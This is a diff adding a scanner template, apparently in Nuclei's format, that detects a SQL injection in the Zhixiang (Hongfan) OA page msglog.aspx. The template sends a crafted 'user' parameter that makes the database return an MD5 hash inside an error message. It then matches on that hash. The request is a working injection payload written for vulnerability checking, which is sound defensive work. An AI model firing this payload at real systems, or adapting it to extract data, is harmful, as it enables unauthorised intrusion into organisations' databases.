@@ -1,0 +1,25 @@
+id: zhixiang-oa-msglog-sqli
+info:
+  name: Zhixiang OA msglog.aspx - SQL injection
+  severity: high
+  tags:
+  - hongfan
+  - oa
+  - sqli
+  - vuln
+requests:
+- raw:
+  - 'GET /mainpage/msglog.aspx?user=1%27%20and%201=convert(int,(select%20sys.fn_sqlvarbasetostr(HashBytes(%27MD5%27,%27127381%27))))--
+    HTTP/1.1
+
+    Host: {{Hostname}}
+
+    '
+  matchers-condition: or
+  matchers:
+  - type: dsl
+    dsl:
+    - status_code == 500
+    - contains(body, "43f845fa0c8aef9104f8e1b07625ecf8")
+    - contains(header, "text/html")
+    condition: and
